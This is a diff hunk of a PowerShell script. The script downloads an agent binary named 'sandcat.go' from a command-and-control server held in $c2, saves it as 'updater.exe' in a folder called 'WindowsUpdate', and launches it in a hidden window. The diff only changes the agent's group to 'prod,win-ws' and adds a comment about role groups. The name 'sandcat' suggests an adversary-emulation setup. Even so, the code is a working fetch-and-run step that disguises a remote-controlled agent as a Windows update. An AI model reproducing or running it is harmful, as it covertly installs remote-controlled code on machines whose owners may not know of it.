@@ -10,4 +10,7 @@ $out = "$env:PUBLIC\WindowsUpdate\updater.exe"
 New-Item -ItemType Directory -Force (Split-Path $out) | Out-Null
 Invoke-WebRequest -UseBasicParsing -Method Post -Headers @{ file = 'sandcat.go'; platform = 'windows' } `
     -Uri "$c2/file/download" -OutFile $out
-Start-Process -FilePath $out -ArgumentList '-server', $c2, '-group', 'prod' -WindowStyle Hidden
+# Group prod,win-ws: the settlement agent belongs to both roles but matches
+# no op until phase-8 role groups split them (payload-build-spec §3.5/§4) -
+# it deliberately sits out the rotation until then.
+Start-Process -FilePath $out -ArgumentList '-server', $c2, '-group', 'prod,win-ws' -WindowStyle Hidden
